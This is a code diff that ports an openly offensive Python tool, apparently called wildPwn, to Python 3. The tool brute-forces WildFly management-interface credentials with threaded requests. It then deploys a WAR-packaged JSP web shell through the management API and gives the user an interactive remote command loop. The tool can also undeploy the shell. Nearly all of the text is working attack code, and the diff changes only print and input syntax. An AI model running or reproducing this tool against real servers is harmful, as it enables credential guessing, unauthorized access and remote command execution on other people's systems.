@@ -1,6 +1,7 @@
-#!/usr/bin/env python
+#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 # Halil DALABASMAZ - BGA Security LLC
+# Vincent Yiu - SYON Security
 
 import json
 import sys
@@ -38,14 +39,14 @@ p       = args.passWord
 proxy   = args.proxy
 timeout = args.timeout
 
-print '          _ _     _______ _    _ _   _ '
-print '         (_) |   | | ___ \ |  | | \ | |'
-print '__      ___| | __| | |_/ / |  | |  \| |'
-print '\ \ /\ / / | |/ _` |  __/| |/\| | . ` |'
-print ' \ V  V /| | | (_| | |   \  /\  / |\  |'
-print '  \_/\_/ |_|_|\__,_\_|    \/  \/\_| \_/'
-print 'Brute forcer and shell deployer for WildFly'
-print ''
+print('          _ _     _______ _    _ _   _ ')
+print('         (_) |   | | ___ \ |  | | \ | |')
+print('__      ___| | __| | |_/ / |  | |  \| |')
+print('\ \ /\ / / | |/ _` |  __/| |/\| | . ` |')
+print(' \ V  V /| | | (_| | |   \  /\  / |\  |')
+print('  \_/\_/ |_|_|\__,_\_|    \/  \/\_| \_/')
+print('Brute forcer and shell deployer for WildFly')
+print('')
 #pip install -U requests[socks]
 proxies = {
     'http': proxy,
@@ -53,36 +54,36 @@ proxies = {
 }
 
 if proxy is None:
-    print "proxy is not set"
+    print("proxy is not set")
 else:
-    print "Proxying via "+proxy
+    print("Proxying via "+proxy)
 
 if mode == "brute":
     if threads >= 11:
-        print "\033[91m\033[1m[!]\033[0m Threads value must be 10 or lower!"
+        print("\033[91m\033[1m[!]\033[0m Threads value must be 10 or lower!")
         sys.exit()
     try:
         userList =open(uList, "r")
     except (IOError):
-        print "\033[91m\033[1m[!]\033[0m Username list file not found, check your file name!"
+        print("\033[91m\033[1m[!]\033[0m Username list file not found, check your file name!")
         sys.exit()
     try:
         passList = open(pList, "r")
     except (IOError):
-        print "\033[91m\033[1m[!]\033[0m Password list file not found, check your file name!"
+        print("\033[91m\033[1m[!]\033[0m Password list file not found, check your file name!")
         sys.exit()
 
     usernames   = list(userList.read().splitlines())
     passwords   = list(passList.read().splitlines())
-    print "\033[94m\033[1m[*]\033[0m Loaded " + str(len(usernames)) + " usernames and " + str(len(passwords)) + " passwords."
-    print "\033[94m\033[1m[*]\033[0m Trying all combinations with " + str(threads) + " threads..."
+    print("\033[94m\033[1m[*]\033[0m Loaded " + str(len(usernames)) + " usernames and " + str(len(passwords)) + " passwords.")
+    print("\033[94m\033[1m[*]\033[0m Trying all combinations with " + str(threads) + " threads...")
     def bruteForce(password, username):
         #print str(username) + str(password)
         tryComb     = requests.post("http://" + target +":9990/management", auth=HTTPDigestAuth(str(username), str(password)),proxies=proxies,timeout=timeout)
         statusCode  = tryComb.status_code
 
         if statusCode == 415:
-            print "\033[92m\033[1m[+]\033[0m Credential Found => " + username + ":" + password
+            print("\033[92m\033[1m[+]\033[0m Credential Found => " + username + ":" + password)
     pool = ThreadPool(threads)
     for x, y in [(x,y) for x in usernames for y in passwords]:
         pool.apply_async(bruteForce , (y, x))
@@ -94,26 +95,26 @@ elif mode == "deploy":
     request = requests.post("http://" + target + ":9990/management/add-content", auth=HTTPDigestAuth(u, p), files=payload,proxies=proxies,timeout=timeout)
     byteValue = request.json()["result"]["BYTES_VALUE"]
     postData = '{"address":[{"deployment":"wildPwn.war"}],"operation":"add","runtime-name":"wildPwn.war","content":[{"hash":{"BYTES_VALUE":"' + byteValue + '"}}],"name":"wildPwn.war","enabled":"true"}'
-    print "\033[94m\033[1m[*]\033[0m Uploading and getting BYTES_VALUES value..."
+    print("\033[94m\033[1m[*]\033[0m Uploading and getting BYTES_VALUES value...")
     deployHeader    = {"Content-Type": "application/json"}
     deployPayload   = requests.post("http://" + target + ":9990/management", headers=deployHeader, auth=HTTPDigestAuth(u, p), data=postData,proxies=proxies,timeout=timeout)
 
-    print "\033[94m\033[1m[*]\033[0m Triggering payload..."
-    print "\033[92m\033[1m[+]\033[0m Everything is OK, GO!\n"
+    print("\033[94m\033[1m[*]\033[0m Triggering payload...")
+    print("\033[92m\033[1m[+]\033[0m Everything is OK, GO!\n")
 
     while True:
-            cmd = raw_input("shell > ")
+            cmd = input("shell > ")
 
             if cmd.strip() == "exit":
-                print "\033[94m\033[1m[*]\033[0m Removing deployed shell..."
+                print("\033[94m\033[1m[*]\033[0m Removing deployed shell...")
                 undeployData    = '{"operation":"remove", "address":[{"deployment":"wildPwn.war"}]}'
                 undeployPayload = requests.post("http://" + target + ":9990/management", headers=deployHeader, auth=HTTPDigestAuth(u, p), data=undeployData,proxies=proxies,timeout=timeout)
                 checkUndeploy   = requests.get("http://" + target + ":" + port + "/wildPwn/wildPwn.jsp?",proxies=proxies,timeout=timeout)
                 if checkUndeploy.status_code != 200:
-                    print "\033[92m\033[1m[+]\033[0m Deployment succesfully removed."
+                    print("\033[92m\033[1m[+]\033[0m Deployment succesfully removed.")
                     sys.exit()
                 else:
-                    print "\033[91m\033[1m[!]\033[0m Deployment cannot remove, please try to manual removing or try again with 'exit' command."
+                    print("\033[91m\033[1m[!]\033[0m Deployment cannot remove, please try to manual removing or try again with 'exit' command.")
             else:
                 cmdRequest = requests.get("http://" + str(target) + ":" + str(port) + "/wildPwn/wildPwn.jsp?cmd=" + str(cmd))
-                print cmdRequest.text
+                print(cmdRequest.text)
